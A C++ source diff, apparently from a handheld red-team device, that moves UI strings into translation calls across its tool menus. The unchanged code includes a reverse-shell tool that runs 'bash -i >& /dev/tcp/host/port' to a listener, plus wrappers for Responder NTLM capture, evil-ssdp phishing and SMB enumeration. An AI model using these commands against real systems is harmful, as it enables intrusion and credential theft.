     if (st.name == "confirmradio") {
         std::vector<MenuEntry> e;
-        e.push_back(stage_entry(vm, id, "Yes, turn radio off", "radio"));
-        e.push_back({ "No", [&vm]() { vm.go_back(); }});
-        return make_options(vm, assets, "Radio off?", std::move(e));
+        e.push_back(stage_entry(vm, id, tr("Yes, turn radio off"), "radio"));
+        e.push_back({tr("No"), [&vm]() { vm.go_back(); }});
+        return make_options(vm, assets, tr("Radio off?"), std::move(e));
     }
     std::vector<MenuEntry> e;
-    e.push_back(stage_entry(vm, id, "Disconnect active", "now"));
-    e.push_back(stage_entry(vm, id, "Turn radio off...", "confirmradio"));
-    return make_options(vm, assets, "Wi-Fi Disconnect", std::move(e));
+    e.push_back(stage_entry(vm, id, tr("Disconnect active"), "now"));
+    e.push_back(stage_entry(vm, id, tr("Turn radio off..."), "confirmradio"));
+    return make_options(vm, assets, tr("Wi-Fi Disconnect"), std::move(e));
 }
 
 struct WifiApPending {
@@ -5868,11 +5877,11 @@ WifiApPending& wifi_ap_pending() {
 
 Worker wifi_start_ap_worker(std::string ssid, std::string psk) {
     return [ssid, psk](Cancel&, const Log& log, const Status& status) {
-        status("starting hotspot " + ssid);
+        status(sfmt(tr("starting hotspot %s"), ssid.c_str()));
         std::string err;
         if (platform::wifi_start_hotspot(ssid, psk, err)) {
             write_text_file(tools::config_file("wifi_ap_ssid.txt"), ssid + "\n");
-            status("hotspot up");
+            status(N_("hotspot up"));
             log("hotspot up: " + ssid);
             log("password: " + psk);
         } else {
@@ -5886,7 +5895,7 @@ Worker wifi_start_ap_worker(std::string ssid, std::string psk) {
 
 Worker wifi_stop_ap_worker() {
     return [](Cancel&, const Log& log, const Status& status) {
-        status("stopping hotspot...");
+        status(N_("stopping hotspot..."));
         std::string err;
         if (platform::wifi_stop_hotspot(err)) log("hotspot stopped");
         else log("stop failed: " + err);
@@ -5895,9 +5904,9 @@ Worker wifi_stop_ap_worker() {
 
 Screen make_wifi_ap(VM& vm, AssetManager& assets, const Stage& st) {
     const ToolId id = ToolId::WifiAp;
-    if (st.name == "stop") return make_run(vm, assets, "Stop AP", wifi_stop_ap_worker());
+    if (st.name == "stop") return make_run(vm, assets, tr("Stop AP"), wifi_stop_ap_worker());
     if (st.name == "askssid") {
-        return make_prompt(vm, assets, "AP SSID", "hotspot name",
+        return make_prompt(vm, assets, tr("AP SSID"), tr("hotspot name"),
                            read_config_value("wifi_ap_ssid.txt", "kvxputer"),
                            [&vm, id](const std::string& v) {
                                const std::string ssid = trim(v);
@@ -5917,7 +5926,7 @@ Screen make_wifi_ap(VM& vm, AssetManager& assets, const Stage& st) {
             std::lock_guard<std::mutex> lock(p.mu);
             ssid = p.ssid;
         }
-        return make_prompt(vm, assets, "AP Password", "min 8 chars for " + ssid, "kvxputer",
+        return make_prompt(vm, assets, tr("AP Password"), sfmt(tr("min 8 chars for %s"), ssid.c_str()), "kvxputer",
                            [&vm, id](const std::string& v) {
                                const std::string psk = trim(v);
                                {
@@ -5936,14 +5945,14 @@ Screen make_wifi_ap(VM& vm, AssetManager& assets, const Stage& st) {
             ssid = p.ssid;
             psk = p.psk;
         }
-        if (ssid.empty()) return make_info(vm, assets, "Start WiFi AP", "empty SSID");
-        if (psk.size() < 8) return make_info(vm, assets, "Start WiFi AP", "password min 8 chars");
-        return make_run(vm, assets, "Start WiFi AP", wifi_start_ap_worker(std::move(ssid), std::move(psk)));
+        if (ssid.empty()) return make_info(vm, assets, tr("Start WiFi AP"), "empty SSID");
+        if (psk.size() < 8) return make_info(vm, assets, tr("Start WiFi AP"), "password min 8 chars");
+        return make_run(vm, assets, tr("Start WiFi AP"), wifi_start_ap_worker(std::move(ssid), std::move(psk)));
     }
     std::vector<MenuEntry> e;
-    e.push_back(stage_entry(vm, id, "Start hotspot...", "askssid"));
-    e.push_back(stage_entry(vm, id, "Stop hotspot", "stop"));
-    return make_options(vm, assets, "Start WiFi AP", std::move(e));
+    e.push_back(stage_entry(vm, id, tr("Start hotspot..."), "askssid"));
+    e.push_back(stage_entry(vm, id, tr("Stop hotspot"), "stop"));
+    return make_options(vm, assets, tr("Start WiFi AP"), std::move(e));
 }
 
 Screen make_jam_detect(VM& vm, AssetManager& assets) {
@@ -5957,7 +5966,7 @@ Worker deauth_ids_worker() {
             log("pick a USB monitor adapter under WiFi → Monitor adapter");
             return;
         }
-        status("Deauth IDS on " + saved);
+        status(sfmt(tr("Deauth IDS on %s"), saved.c_str()));
         std::string err;
         if (!platform::run_deauth_ids(saved, cancel, log, err) && !err.empty()) log(err);
         status("stopped");
@@ -5965,7 +5974,7 @@ Worker deauth_ids_worker() {
 }
 
 Screen make_badusb_hunter(VM& vm, AssetManager& assets) {
-    return make_info_card(vm, assets, "BadUSB Hunter",
+    return make_info_card(vm, assets, tr("BadUSB Hunter"),
                           [](Cancel&, screen::InfoScreen::Fields& fields, std::string& status,
                              view::StatusPillKind& kind) {
                               std::string err;
@@ -5977,8 +5986,8 @@ Screen make_badusb_hunter(VM& vm, AssetManager& assets) {
                                   return;
                               }
                               if (devices.empty()) {
-                                  fields.push_back({"usb", "no devices"});
-                                  status = "none";
+                                  fields.push_back({"usb", tr("no devices")});
+                                  status = N_("none");
                                   kind = view::StatusPillKind::Missing;
                                   return;
                               }
@@ -5986,21 +5995,21 @@ Screen make_badusb_hunter(VM& vm, AssetManager& assets) {
                               for (const auto& d : devices) {
                                   std::string title = d.sys_name + " " + d.vendor_id + ":" + d.product_id;
                                   std::string body = d.product.empty() ? d.manufacturer : d.product;
-                                  if (body.empty()) body = "class " + d.device_class;
+                                  if (body.empty()) body = sfmt(tr("class %s"), d.device_class.c_str());
                                   if (d.suspicious) {
                                       ++flagged;
-                                      body = "! " + body + " — " + d.suspicion_reason;
+                                      body = "! " + body + " — " + tr(d.suspicion_reason.c_str());
                                   }
                                   fields.push_back({title, body});
                                   for (const auto& iface : d.interfaces) {
-                                      fields.push_back({"  iface", iface});
+                                      fields.push_back({N_("iface"), iface});
                                   }
                               }
                               if (flagged > 0) {
-                                  status = sfmt("%d HID keyboard", flagged);
+                                  status = sfmt(trn("%d HID keyboard", "%d HID keyboards", flagged), flagged);
                                   kind = view::StatusPillKind::Busy;
                               } else {
-                                  status = sfmt("%zu device(s)", devices.size());
+                                  status = sfmt(trn("%zu device", "%zu devices", devices.size()), devices.size());
                                   kind = view::StatusPillKind::Ok;
                               }
                           });
@@ -6016,7 +6025,7 @@ bool parse_bssid_bytes(const std::string& text, uint8_t out[6]) {
 
 Screen make_wifi_ap_info(VM& vm, AssetManager& assets) {
     return make_info_card(
-        vm, assets, "AP info",
+        vm, assets, tr("AP info"),
         [](Cancel& cancel, const screen::InfoScreen::PublishFn& publish) {
             using Fields = screen::InfoScreen::Fields;
             auto build_base = [](Fields& fields, std::string& status, view::StatusPillKind& kind,
@@ -6029,11 +6038,11 @@ Screen make_wifi_ap_info(VM& vm, AssetManager& assets) {
                 if (link.associated) {
                     if (!link.ssid.empty()) fields.push_back({"SSID", link.ssid});
                     if (!link.bssid.empty()) fields.push_back({"BSSID", link.bssid});
-                    if (link.channel > 0) fields.push_back({"channel", std::to_string(link.channel)});
+                    if (link.channel > 0) fields.push_back({N_("channel"), std::to_string(link.channel)});
                     if (link.frequency_mhz > 0)
-                        fields.push_back({"freq", std::to_string(link.frequency_mhz) + " MHz"});
-                    if (link.signal >= 0) fields.push_back({"signal", std::to_string(link.signal) + "%"});
-                    if (!link.security.empty()) fields.push_back({"security", link.security});
+                        fields.push_back({N_("freq"), std::to_string(link.frequency_mhz) + " MHz"});
+                    if (link.signal >= 0) fields.push_back({N_("signal"), std::to_string(link.signal) + "%"});
+                    if (!link.security.empty()) fields.push_back({N_("security"), link.security});
                     if (link.associated && !link.bssid.empty()) {
                         platform::WifiAp probe;
                         probe.bssid = link.bssid;
@@ -6042,24 +6051,24 @@ Screen make_wifi_ap_info(VM& vm, AssetManager& assets) {
                         const char* pmf = platform::wifi_pmf_label(one[0].pmf);
                         fields.push_back({"PMF", (pmf && pmf[0]) ? pmf : "—"});
                     }
-                    if (!link.bitrate.empty()) fields.push_back({"bitrate", link.bitrate});
-                    if (!link.mode.empty()) fields.push_back({"mode", link.mode});
+                    if (!link.bitrate.empty()) fields.push_back({N_("bitrate"), link.bitrate});
+                    if (!link.mode.empty()) fields.push_back({N_("mode"), link.mode});
                     const std::string psk = platform::wifi_connection_psk(link.connection);
-                    if (!psk.empty()) fields.push_back({"password", psk});
+                    if (!psk.empty()) fields.push_back({N_("password"), psk});
                 } else {
-                    fields.push_back({"SSID", "(not associated)"});
+                    fields.push_back({"SSID", tr("(not associated)")});
                 }
 
-                fields.push_back({"iface", iface.name.empty() ? "(none)" : iface.name});
-                fields.push_back({"kind", iface.kind.empty() ? "-" : iface.kind});
-                fields.push_back({"state", iface.state.empty() ? "-" : iface.state});
+                fields.push_back({N_("iface"), iface.name.empty() ? tr("(none)") : iface.name});
+                fields.push_back({N_("kind"), iface.kind.empty() ? "-" : iface.kind});
+                fields.push_back({N_("state"), iface.state.empty() ? "-" : iface.state});
                 fields.push_back({"ipv4", iface.ipv4.empty() ? "-" : iface.ipv4});
-                if (iface.prefix >= 0) fields.push_back({"prefix", std::to_string(iface.prefix)});
-                fields.push_back({"gateway", iface.gateway.empty() ? "-" : iface.gateway});
+                if (iface.prefix >= 0) fields.push_back({N_("prefix"), std::to_string(iface.prefix)});
+                fields.push_back({N_("gateway"), iface.gateway.empty() ? "-" : iface.gateway});
                 fields.push_back({"dns", iface.dns.empty() ? "-" : iface.dns});
                 if (!iface.hw_address.empty()) fields.push_back({"hw", iface.hw_address});
 
-                status = link.associated ? (link.ssid.empty() ? "associated" : link.ssid)
+                status = link.associated ? (link.ssid.empty() ? N_("associated") : link.ssid)
                                          : (iface.state.empty() ? "ok" : iface.state);
                 kind = view::StatusPillKind::Ok;
             };
@@ -6073,7 +6082,7 @@ Screen make_wifi_ap_info(VM& vm, AssetManager& assets) {
             const std::string mon = platform::load_monitor_iface();
             const bool have_mon = !platform::monitor_iface_is_onboard(mon);
             if (!have_mon) {
-                fields.push_back({"clients", "need USB monitor adapter"});
+                fields.push_back({N_("clients"), tr("need USB monitor adapter")});
                 publish(fields, status, kind);
                 while (!cancel) std::this_thread::sleep_for(std::chrono::milliseconds(200));
                 return;
@@ -6081,7 +6090,7 @@ Screen make_wifi_ap_info(VM& vm, AssetManager& assets) {
 
             const uint16_t link_mhz = platform::wifi_channel_to_freq(static_cast<uint8_t>(link.channel));
             if (!link.associated || link_mhz == 0 || link.bssid.empty()) {
-                fields.push_back({"clients", "associate first (2.4/5 GHz)"});
+                fields.push_back({N_("clients"), tr("associate first (2.4/5 GHz)")});
                 publish(fields, status, kind);
                 while (!cancel) std::this_thread::sleep_for(std::chrono::milliseconds(200));
                 return;
@@ -6111,7 +6120,7 @@ Screen make_wifi_ap_info(VM& vm, AssetManager& assets) {
             std::map<std::string, int> sta_rssi; // MAC → last rssi
             auto publish_clients = [&]() {
                 Fields out = base;
-                out.push_back({"clients", sfmt("%zu on ch%d", sta_rssi.size(), link.channel)});
+                out.push_back({N_("clients"), sfmt(tr("%zu on channel %d"), sta_rssi.size(), link.channel)});
                 int n = 0;
                 for (const auto& kv : sta_rssi) {
                     out.push_back(
@@ -6212,9 +6221,9 @@ Screen make_loot_console(VM& vm, AssetManager& assets, const Stage& st) {
     }
     if (st.name == "delconfirm") {
         std::vector<MenuEntry> e;
-        e.push_back(stage_entry(vm, id, "Yes, delete", "delete", st.arg));
-        e.push_back({ "No", [&vm]() { vm.go_back(); }});
-        return make_options(vm, assets, "Delete?", std::move(e));
+        e.push_back(stage_entry(vm, id, tr("Yes, delete"), "delete", st.arg));
+        e.push_back({tr("No"), [&vm]() { vm.go_back(); }});
+        return make_options(vm, assets, tr("Delete?"), std::move(e));
     }
     if (st.name == "delete") {
         if (!safe_file_name(st.arg)) return make_info(vm, assets, "Loot", "Bad file name");
@@ -6222,7 +6231,7 @@ Screen make_loot_console(VM& vm, AssetManager& assets, const Stage& st) {
         const std::string path = platform::resolve_under_root(dir, st.arg, err);
         std::error_code ec;
         if (!path.empty()) fs::remove(path, ec);
-        return make_info(vm, assets, "Loot", ec ? "Delete failed" : "Deleted");
+        return make_info(vm, assets, "Loot", ec ? "Delete failed" : tr("Deleted"));
     }
     if (st.name == "export") {
         std::vector<std::string> names;
@@ -6245,15 +6254,15 @@ Screen make_loot_console(VM& vm, AssetManager& assets, const Stage& st) {
             std::string first;
             if (in) std::getline(in, first);
             if (!first.empty() && first.back() == '\r') first.pop_back();
-            const std::string prev = redact_line(first.substr(0, 48));
+            const std::string prev = redact_line(i18n::clip(first, 48));
             out << '"' << n << "\",\"" << prev << "\"\n";
         }
         return make_info(vm, assets, "Loot", "Exported " + out_path);
     }
     if (st.name == "entry") {
         std::vector<MenuEntry> e;
-        e.push_back(stage_entry(vm, id, "View", "view", st.arg));
-        e.push_back(stage_entry(vm, id, "Delete...", "delconfirm", st.arg));
+        e.push_back(stage_entry(vm, id, tr("View"), "view", st.arg));
+        e.push_back(stage_entry(vm, id, tr("Delete..."), "delconfirm", st.arg));
         return make_options(vm, assets, st.arg, std::move(e));
     }
     std::vector<std::string> names;
@@ -6267,17 +6276,17 @@ Screen make_loot_console(VM& vm, AssetManager& assets, const Stage& st) {
     }
     std::sort(names.begin(), names.end());
     std::vector<MenuEntry> e;
-    e.push_back(stage_entry(vm, id, "Export merged CSV", "export"));
+    e.push_back(stage_entry(vm, id, tr("Export merged CSV"), "export"));
     for (const auto& n : names) {
         std::ifstream in((fs::path(dir) / n).string());
         std::string first;
         if (in) std::getline(in, first);
         if (!first.empty() && first.back() == '\r') first.pop_back();
-        const std::string label = n + ": " + redact_line(first).substr(0, 16);
+        const std::string label = n + ": " + i18n::clip(redact_line(first), 16);
         e.push_back(stage_entry(vm, id, label, "entry", n));
     }
-    if (names.empty()) e.push_back({"No .txt/.csv in " + dir, [&vm]() { vm.go_back(); }});
-    return make_options(vm, assets, "Loot Console", std::move(e));
+    if (names.empty()) e.push_back({sfmt(tr("No .txt/.csv in %s"), dir.c_str()), [&vm]() { vm.go_back(); }});
+    return make_options(vm, assets, tr("Loot Console"), std::move(e));
 }
 
 // Captured-network review. Parses every capture file (the Handshake and Kvxgotchi
@@ -6298,7 +6307,7 @@ Screen make_check_handshakes(VM& vm, AssetManager& assets, const Stage&) {
         std::atomic<bool> dirty{true};
     };
     auto sh = std::make_shared<Shared>();
-    static const char* const kFilterName[] = {"Both", "Handshakes", "Networks"};
+    static const char* const kFilterName[] = {N_("Both"), N_("Handshakes"), N_("Networks")};
     auto keep = [](int f, const screen::WardriveRow& r) {
         const bool hs = r.mark == "HANDSHAKE";
         return f == 0 || (f == 1 && hs) || (f == 2 && !hs);
@@ -6390,16 +6399,16 @@ Screen make_check_handshakes(VM& vm, AssetManager& assets, const Stage&) {
         }
     };
 
-    auto scr = std::make_unique<screen::WardriveScreen>(vm, assets, "Captured Nets", "SSID",
+    auto scr = std::make_unique<screen::WardriveScreen>(vm, assets, tr("Captured Nets"), "SSID",
                                                         std::move(worker), on_key);
     scr->set_show_rssi(false);
-    scr->set_column_headers("", "", "Handshake");
+    scr->set_column_headers("", "", tr("Handshake"));
     scr->set_tab_menu([sh, set_filter]() {
         const int cur = sh->filter.load();
         std::vector<view::widgets::ContextAction> acts;
         for (int f = 0; f < 3; ++f) {
             view::widgets::ContextAction a;
-            a.label = kFilterName[f];
+            a.label = tr(kFilterName[f]);
             a.active = (f == cur);
             a.on_select = [set_filter, f]() { set_filter(f); };
             acts.push_back(std::move(a));
@@ -6432,7 +6441,7 @@ Screen make_ntlm_clean(VM& vm, AssetManager& assets, const Stage& st) {
         for (const auto& h : out) o << h << '\n';
         return make_info(vm, assets,
                          "NTLM Clean",
-                         sfmt("Kept %d unique\nDropped %d dups", static_cast<int>(out.size()),
+                         sfmt(tr("Kept %d unique\nDropped %d dups"), static_cast<int>(out.size()),
                               static_cast<int>(lines.size()) - static_cast<int>(out.size())));
     }
     if (st.name == "list") {
@@ -6446,12 +6455,12 @@ Screen make_ntlm_clean(VM& vm, AssetManager& assets, const Stage& st) {
             lines.push_back(ntlm_mask_line(l));
         }
         if (lines.empty()) lines.push_back("No hashes in loot/ntlm.txt");
-        return make_results(vm, assets, "NTLM hashes", std::move(lines));
+        return make_results(vm, assets, tr("NTLM hashes"), std::move(lines));
     }
     std::vector<MenuEntry> e;
-    e.push_back(stage_entry(vm, id, "List (masked)", "list"));
-    e.push_back(stage_entry(vm, id, "Clean duplicates", "clean"));
-    return make_options(vm, assets, "NTLM Clean", std::move(e));
+    e.push_back(stage_entry(vm, id, tr("List (masked)"), "list"));
+    e.push_back(stage_entry(vm, id, tr("Clean duplicates"), "clean"));
+    return make_options(vm, assets, tr("NTLM Clean"), std::move(e));
 }
 
 Screen make_tv_b_gone(VM& vm, AssetManager& assets, const Stage& st) {
@@ -6489,8 +6498,8 @@ Screen make_tv_b_gone(VM& vm, AssetManager& assets, const Stage& st) {
                         });
     }
     std::vector<MenuEntry> e;
-    e.push_back(stage_entry(vm, id, "Region NA", "run", "NA"));
-    e.push_back(stage_entry(vm, id, "Region EU", "run", "EU"));
+    e.push_back(stage_entry(vm, id, tr("Region NA"), "run", "NA"));
+    e.push_back(stage_entry(vm, id, tr("Region EU"), "run", "EU"));
     return make_options(vm, assets, "TV-B-Gone", std::move(e));
 }
 
@@ -6502,7 +6511,7 @@ Screen make_tagtinker(VM& vm, AssetManager& assets, const Stage& st) {
         tools::tagtinker::barcode_to_plid(arg.c_str(), plid);
     };
     if (st.name == "ask") {
-        return make_prompt(vm, assets, "TagTinker", "17-digit barcode (empty=broadcast)", "",
+        return make_prompt(vm, assets, "TagTinker", tr("17-digit barcode (empty=broadcast)"), "",
                            [&vm, id](const std::string& v) {
                                const std::string t = trim(v);
                                nav(vm, id, "menu", t.empty() ? "broadcast" : t);
@@ -6560,20 +6569,20 @@ Screen make_tagtinker(VM& vm, AssetManager& assets, const Stage& st) {
     if (st.name == "menu") {
         const std::string key = st.arg.empty() ? "broadcast" : st.arg;
         std::vector<MenuEntry> e;
-        e.push_back(stage_entry(vm, id, "LED ON", "send", "ledon|" + key));
-        e.push_back(stage_entry(vm, id, "LED OFF", "send", "ledoff|" + key));
-        e.push_back(stage_entry(vm, id, "Ping", "send", "ping|" + key));
-        e.push_back(stage_entry(vm, id, "Refresh", "send", "refresh|" + key));
-        e.push_back(stage_entry(vm, id, "Page flip (broadcast)", "send", "page|" + key));
-        e.push_back(stage_entry(vm, id, "Set barcode...", "ask"));
+        e.push_back(stage_entry(vm, id, tr("LED ON"), "send", "ledon|" + key));
+        e.push_back(stage_entry(vm, id, tr("LED OFF"), "send", "ledoff|" + key));
+        e.push_back(stage_entry(vm, id, tr("Ping"), "send", "ping|" + key));
+        e.push_back(stage_entry(vm, id, tr("Refresh"), "send", "refresh|" + key));
+        e.push_back(stage_entry(vm, id, tr("Page flip (broadcast)"), "send", "page|" + key));
+        e.push_back(stage_entry(vm, id, tr("Set barcode..."), "ask"));
         return make_options(vm, assets, "TagTinker ESL", std::move(e));
     }
     return make_tagtinker(vm, assets, Stage{"menu", "broadcast"});
 }
 
 Screen make_ir_carrier(VM& vm, AssetManager& assets) {
-    return make_run(vm, assets, "IR Carrier", [](Cancel& cancel, const Log& log, const Status& status) {
-        status("38 kHz up to 8s");
+    return make_run(vm, assets, tr("IR Carrier"), [](Cancel& cancel, const Log& log, const Status& status) {
+        status(N_("38 kHz, up to 8 s"));
         const auto r = platform::send_carrier(38000, 8000, cancel_ptr(cancel));
         if (cancel) log("Stopped");
         else if (!r.ok) log(r.error.empty() ? "IR unavailable" : r.error);
@@ -6591,7 +6600,7 @@ Screen make_smb_status(VM& vm, AssetManager& assets, const Stage& st) {
     const ToolId id = ToolId::SmbStatus;
     if (st.name == "run") {
         const std::string host = trim(st.arg);
-        return make_run(vm, assets, "SMB Status", [host](Cancel& cancel, const Log& log, const Status&) {
+        return make_run(vm, assets, tr("SMB Status"), [host](Cancel& cancel, const Log& log, const Status&) {
             if (host.empty() || !valid_host(host)) {
                 log("bad host");
                 return;
@@ -6604,7 +6613,7 @@ Screen make_smb_status(VM& vm, AssetManager& assets, const Stage& st) {
             log(sfmt("445/tcp %s", p445.open ? "open" : "closed"));
         });
     }
-    return ask_then(vm, assets, id, "SMB Status", "host IP", default_gateway_hint(), "run");
+    return ask_then(vm, assets, id, tr("SMB Status"), tr("host IP"), default_gateway_hint(), "run");
 }
 
 // Per-tool help text for the ported attack/capture tools (shown by the H key / Help
@@ -6729,10 +6738,10 @@ Screen offer_if_missing(VM& vm, AssetManager& assets, const std::string& title,
         if (!which_bin(b).empty()) continue;
         const auto* d = kvx::redteam::find_bin(b);
         if (!d) continue;
-        e.push_back(stage_entry(vm, ToolId::InstallTools, std::string("Install ") + d->label, "install", d->id));
+        e.push_back(stage_entry(vm, ToolId::InstallTools, sfmt(tr("Install %s"), d->label), "install", d->id));
     }
     if (e.empty()) return {};
-    e.push_back(stage_entry(vm, ToolId::InstallTools, "Install all", "install"));
+    e.push_back(stage_entry(vm, ToolId::InstallTools, tr("Install all"), "install"));
     return make_options(vm, assets, title, std::move(e));
 }
 
@@ -6741,7 +6750,7 @@ Screen offer_if_missing(VM& vm, AssetManager& assets, const std::string& title,
 Screen make_install_tools(VM& vm, AssetManager& assets, const Stage& st) {
     const ToolId id = ToolId::InstallTools;
     if (st.name == "status") {
-        return make_run(vm, assets, "Tool status", [](Cancel&, const Log& log, const Status& status) {
+        return make_run(vm, assets, tr("Tool status"), [](Cancel&, const Log& log, const Status& status) {
             int missing = 0;
             for (const auto& d : kvx::redteam::kDeps) {
                 const bool have = !which_bin(d.bin).empty();
@@ -6755,24 +6764,24 @@ Screen make_install_tools(VM& vm, AssetManager& assets, const Stage& st) {
     }
     if (st.name == "install") {
         if (which_bin("apt-get").empty())
-            return make_info(vm, assets, "Install Tools",
+            return make_info(vm, assets, tr("Install Tools"),
                              "apt-get was not found. This device is not Debian/apt-based; install the "
                              "tools with your own package manager.");
         const std::string which = trim(st.arg);
         if (!which.empty() && !kvx::redteam::find_id(which))
-            return make_info(vm, assets, "Install Tools", "Unknown tool.");
+            return make_info(vm, assets, tr("Install Tools"), "Unknown tool.");
         const std::string param = which.empty() ? "install" : ("install:" + which);
         if (Screen need = require_root_session(vm, assets, id, param); need) return need;
         const auto* dep = which.empty() ? nullptr : kvx::redteam::find_id(which);
-        const std::string title = dep ? (std::string("Install ") + dep->label) : "Install all";
+        const std::string title = dep ? sfmt(tr("Install %s"), dep->label) : std::string(tr("Install all"));
         return make_run(vm, assets, title,
                         root_stream_worker(title, {"/bin/bash", "-c", kvx::redteam::install_cmd(which)}),
                         tool_help(id));
     }
     std::vector<MenuEntry> e;
-    e.push_back(stage_entry(vm, id, "Check status", "status"));
-    e.push_back(stage_entry(vm, id, "Install all", "install"));
-    return make_options(vm, assets, "Red-team tools setup", std::move(e));
+    e.push_back(stage_entry(vm, id, tr("Check status"), "status"));
+    e.push_back(stage_entry(vm, id, tr("Install all"), "install"));
+    return make_options(vm, assets, tr("Red-team tools setup"), std::move(e));
 }
 
 // Responder: LLMNR / NBT-NS / mDNS poisoning + NTLMv2 capture. Wraps the installed
@@ -6780,15 +6789,15 @@ Screen make_install_tools(VM& vm, AssetManager& assets, const Stage& st) {
 // mDNS-poison family (they are the same tool's roles).
 Screen make_responder(VM& vm, AssetManager& assets, const Stage& st) {
     const ToolId id = ToolId::NetResponder;
-    if (Screen miss = offer_if_missing(vm, assets, "Responder", {"responder"})) return miss;
+    if (Screen miss = offer_if_missing(vm, assets, tr("Responder"), {"responder"})) return miss;
     if (Screen need = require_root_session(vm, assets, id, st.name); need) return need;
     const std::string bin = which_bin("responder");
     std::string err;
     const auto ifc = platform::default_route_iface(err);
     if (ifc.name.empty())
-        return make_info(vm, assets, "Responder",
+        return make_info(vm, assets, tr("Responder"),
                          "No active network interface" + (err.empty() ? std::string() : ": " + err));
-    return make_run(vm, assets, "Responder",
+    return make_run(vm, assets, tr("Responder"),
                     root_stream_worker("responder on " + ifc.name, {bin, "-I", ifc.name, "-wv"}), tool_help(id));
 }
 
@@ -6800,32 +6809,32 @@ Screen make_reverse_shell(VM& vm, AssetManager& assets, const Stage& st) {
         std::string host;
         uint16_t port = 0;
         if (!split_host_port(trim(st.arg), host, port, 0) || port == 0 || !valid_host(host))
-            return make_info(vm, assets, "Reverse Shell", "Enter a listener as host:port (e.g. 10.0.0.5:4444).");
+            return make_info(vm, assets, tr("Reverse Shell"), "Enter a listener as host:port (e.g. 10.0.0.5:4444).");
         if (Screen need = require_root_session(vm, assets, id, "run:" + st.arg); need) return need;
         const std::string tgt = host + ":" + std::to_string(port);
         // The inner shell's I/O goes to the socket, so nothing streams here; say so.
         const std::string cmd = "echo 'dialed " + tgt +
                                 " - shell I/O is on your listener; Esc closes'; "
                                 "bash -i >& /dev/tcp/" + host + "/" + std::to_string(port) + " 0>&1";
-        return make_run(vm, assets, "Reverse Shell",
+        return make_run(vm, assets, tr("Reverse Shell"),
                         root_stream_worker("reverse shell -> " + tgt, {"/bin/bash", "-c", cmd}), tool_help(id));
     }
-    return ask_then(vm, assets, id, "Reverse Shell", "listener host:port (e.g. 10.0.0.5:4444)", "", "run");
+    return ask_then(vm, assets, id, tr("Reverse Shell"), "listener host:port (e.g. 10.0.0.5:4444)", "", "run");
 }
 
 // EAP Identity Sniff: passive capture of 802.1X EAPOL frames on the active iface
 // (wraps tcpdump). Read-only; no transmit.
 Screen make_eap_sniff(VM& vm, AssetManager& assets, const Stage& st) {
     const ToolId id = ToolId::NetEapSniff;
-    if (Screen miss = offer_if_missing(vm, assets, "EAP Sniff", {"tcpdump"})) return miss;
+    if (Screen miss = offer_if_missing(vm, assets, tr("EAP Sniff"), {"tcpdump"})) return miss;
     if (Screen need = require_root_session(vm, assets, id, st.name); need) return need;
     const std::string bin = which_bin("tcpdump");
     std::string err;
     const auto ifc = platform::default_route_iface(err);
     if (ifc.name.empty())
-        return make_info(vm, assets, "EAP Sniff",
+        return make_info(vm, assets, tr("EAP Sniff"),
                          "No active network interface" + (err.empty() ? std::string() : ": " + err));
-    return make_run(vm, assets, "EAP Sniff",
+    return make_run(vm, assets, tr("EAP Sniff"),
                     root_stream_worker("sniffing EAPOL on " + ifc.name,
                                        {bin, "-l", "-n", "-A", "-i", ifc.name, "ether proto 0x888e"}), tool_help(id));
 }
@@ -6837,17 +6846,17 @@ Screen make_ssdp_poison(VM& vm, AssetManager& assets, const Stage& st) {
     if (Screen need = require_root_session(vm, assets, id, st.name); need) return need;
     const std::string bin = which_bin("evil-ssdp");
     if (bin.empty())
-        return make_info(vm, assets, "SSDP Poisoner",
+        return make_info(vm, assets, tr("SSDP Poisoner"),
                          "evil-ssdp is not installed.\n\nIt is not in Debian apt, so Install Tools "
                          "cannot fetch it. Install it from the evil-ssdp project.");
     std::string err;
     const auto ifc = platform::default_route_iface(err);
     if (ifc.name.empty())
-        return make_info(vm, assets, "SSDP Poisoner",
+        return make_info(vm, assets, tr("SSDP Poisoner"),
                          "No active network interface" + (err.empty() ? std::string() : ": " + err));
     // evil-ssdp serves its phishing page from a bundled template; without -t newer
     // versions error out. "microsoft-azure" is one of its shipped sets.
-    return make_run(vm, assets, "SSDP Poisoner",
+    return make_run(vm, assets, tr("SSDP Poisoner"),
                     root_stream_worker("evil-ssdp on " + ifc.name,
                                        {bin, "-t", "microsoft-azure", ifc.name}),
                     tool_help(id));
@@ -6858,12 +6867,12 @@ Screen make_ssdp_poison(VM& vm, AssetManager& assets, const Stage& st) {
 Screen make_smb_enum(VM& vm, AssetManager& assets, const Stage& st) {
     const ToolId id = ToolId::NetSmbEnum;
     if (which_bin("enum4linux-ng").empty() && which_bin("enum4linux").empty() && which_bin("smbclient").empty()) {
-        if (Screen miss = offer_if_missing(vm, assets, "SMB Enum", {"enum4linux-ng", "smbclient"})) return miss;
+        if (Screen miss = offer_if_missing(vm, assets, tr("SMB Enum"), {"enum4linux-ng", "smbclient"})) return miss;
     }
     if (st.name == "run") {
         const std::string host = trim(st.arg);
         if (host.empty() || !valid_host(host))
-            return make_info(vm, assets, "SMB Enum", "Enter a host IP or name (e.g. 192.168.1.10).");
+            return make_info(vm, assets, tr("SMB Enum"), "Enter a host IP or name (e.g. 192.168.1.10).");
         // Stream the output so a slow enum4linux fills the log live and Esc cancels,
         // instead of a blank screen for up to a minute. Runs under the elevated session.
         if (Screen need = require_root_session(vm, assets, id, "run:" + st.arg); need) return need;
@@ -6875,10 +6884,10 @@ Screen make_smb_enum(VM& vm, AssetManager& assets, const Stage& st) {
             "command -v nmblookup >/dev/null 2>&1 && { echo; echo '== names (nmblookup -A) =='; "
             "timeout 15 nmblookup -A " + host + "; }; "
             "else echo 'install smbclient or enum4linux-ng'; fi";
-        return make_run(vm, assets, "SMB Enum",
+        return make_run(vm, assets, tr("SMB Enum"),
                         root_stream_worker("enumerating " + host, {"/bin/bash", "-c", cmd}), tool_help(id));
     }
-    return ask_then(vm, assets, id, "SMB Enum", "host IP", default_gateway_hint(), "run");
+    return ask_then(vm, assets, id, tr("SMB Enum"), tr("host IP"), default_gateway_hint(), "run");
 }
 
 // Switch DNS: point the device resolver at a chosen DNS server (writes
@@ -6887,30 +6896,30 @@ Screen make_switch_dns(VM& vm, AssetManager& assets, const Stage& st) {
     const ToolId id = ToolId::NetSwitchDns;
     if (st.name == "run") {
         const std::string dns = trim(st.arg);
-        if (dns.empty() || !valid_host(dns)) return make_info(vm, assets, "Switch DNS", "Enter a DNS server IP.");
+        if (dns.empty() || !valid_host(dns)) return make_info(vm, assets, tr("Switch DNS"), "Enter a DNS server IP.");
